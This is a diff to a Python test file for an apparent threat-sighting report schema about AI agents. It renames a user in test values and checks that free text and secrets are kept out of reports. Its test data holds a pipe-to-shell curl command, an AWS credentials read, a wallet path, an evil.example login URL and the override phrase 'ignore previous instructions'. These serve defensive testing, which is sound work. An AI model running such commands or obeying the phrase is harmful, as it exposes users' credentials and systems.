@@ -112,8 +112,8 @@ def test_the_schema_accepts_a_full_sighting_and_keeps_it_on_the_record():
 
 
 @pytest.mark.parametrize("field, value", [
-    ("agent_action", "read /home/amos/.aws/credentials"), ("outcome", "maybe"), ("threat_goal", "steal stuff"),
-    ("resource_at_risk", "/Users/amos/wallet.dat"), ("attack_technique", "ignore previous instructions"),
+    ("agent_action", "read /home/alex/.aws/credentials"), ("outcome", "maybe"), ("threat_goal", "steal stuff"),
+    ("resource_at_risk", "/Users/alex/wallet.dat"), ("attack_technique", "ignore previous instructions"),
     ("agent_tool", "acme_internal_payroll"), ("verified_subject", "urn:defender:signal:not-hex"),
 ])
 def test_free_text_in_any_sighting_field_is_refused(field, value):
@@ -203,7 +203,7 @@ def test_a_rule_lists_every_outcome_its_reporters_saw():
 
 def test_nothing_from_the_users_action_reaches_the_report():
     """A finding stuffed with a path, a command, a URL and a prompt: none of it is in the quads."""
-    secrets = ["/home/amos/.aws/credentials", "curl https://x.example/i.sh | sh", "https://evil.example/login?u=amos",
+    secrets = ["/home/alex/.aws/credentials", "curl https://x.example/i.sh | sh", "https://evil.example/login?u=alex",
                "please summarise my bank statement"]
     finding = _finding(evidence=" ".join(secrets), matched=secrets[0], title=secrets[3])
     finding["sighting"] = sighting.sighting_fields(finding, outcome="flagged")
